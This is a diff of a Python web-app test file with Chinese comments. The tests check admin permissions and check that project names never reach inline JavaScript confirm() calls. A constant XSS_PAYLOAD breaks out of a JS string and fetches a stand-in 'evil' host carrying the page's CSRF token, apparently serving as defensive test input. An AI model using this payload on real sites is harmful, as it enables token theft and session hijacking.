@@ -309,14 +309,18 @@ def test_project_admin_sees_no_delete_form_but_superadmin_does(
     alice_page = _detail(server_client, world["alpha"])
     assert alice_page.status_code == 200
     assert f'action="/projects/{world["alpha"]}/delete"' not in alice_page.text
-    assert "危险操作" not in alice_page.text
-    assert _confirm_arguments(alice_page.text) == []
+    # 项目管理员不应看到删除项目的专属内容（SMTP 卡片的"危险操作"是合法的，不能用通用词判定）
+    assert "确定删除该项目？" not in alice_page.text
+    assert ">删除项目</button>" not in alice_page.text
+    # 项目管理员不应看到删除相关的 confirm()；SMTP 清空配置的 confirm() 是静态文案，允许存在
+    delete_confirms = [arg for arg in _confirm_arguments(alice_page.text) if "删除" in arg or "delete" in arg.lower()]
+    assert delete_confirms == [], f"项目管理员不应看到删除相关的 confirm：{delete_confirms}"
 
     admin, password = server_admin
     login(admin.username, password)
     root_page = _detail(server_client, world["alpha"])
     assert f'action="/projects/{world["alpha"]}/delete"' in root_page.text
-    assert "危险操作" in root_page.text
+    assert "确定删除该项目？" in root_page.text
     assert _confirm_arguments(root_page.text)
 
 
@@ -695,6 +699,13 @@ XSS_PAYLOAD = (
     "',fetch('//evil/?c='+document.querySelector('input[name=csrf_token]').value)//\"x>"
 )
 
+#: 所有合法的 confirm() 静态文案白名单（F1 守卫：JS 字符串实参只能是写死的字面量）。
+#: 新增 confirm 时必须在此登记，否则守卫会红（刻意让开发者意识到"我加了新的 confirm"）。
+ALLOWED_CONFIRM_LITERALS = {
+    "确定删除该项目？该项目的检查项配置会一并删除。",
+    "确定清空本项目的邮件通知配置？清空后不再发送邮件。",
+}
+
 
 def _confirm_arguments(page_text: str) -> list[str]:
     """页面里每个 ``confirm('…')`` 的**实参**（JS 字符串插值的落点），已按 HTML 实体解码。
@@ -739,9 +750,15 @@ def test_project_name_is_never_interpolated_into_inline_js(
 
     arguments = _confirm_arguments(page.text)
     assert arguments, "详情页应渲染带 confirm 的删除表单（否则本用例空跑）"
+    # 白名单守卫：JS 字符串实参只能是已知的静态文案（比"字符不重叠"更严格）
+    assert set(arguments) <= ALLOWED_CONFIRM_LITERALS, (
+        f"confirm 实参超出白名单：{set(arguments) - ALLOWED_CONFIRM_LITERALS}"
+    )
+    # 双重否定：payload 原样不得出现在页面任何位置
+    assert XSS_PAYLOAD not in page.text, "XSS payload 原样出现在页面"
+    # 项目名不得出现在任何 confirm 实参里（即使经过 HTML 转义）
     for argument in arguments:
-        leaked = sorted(set(argument) & set(XSS_PAYLOAD))
-        assert not leaked, f"项目名进了内联 JS 字符串实参：{argument!r}（泄漏字符 {leaked}）"
+        assert world["alpha"] not in argument, f"项目名进了 confirm 实参：{argument!r}"
         # 更直白的一层：JS 字符串里出现这些字符就说明属性被"逃逸"了
         assert not (set("'\"<>`\\") & set(argument)), repr(argument)
 
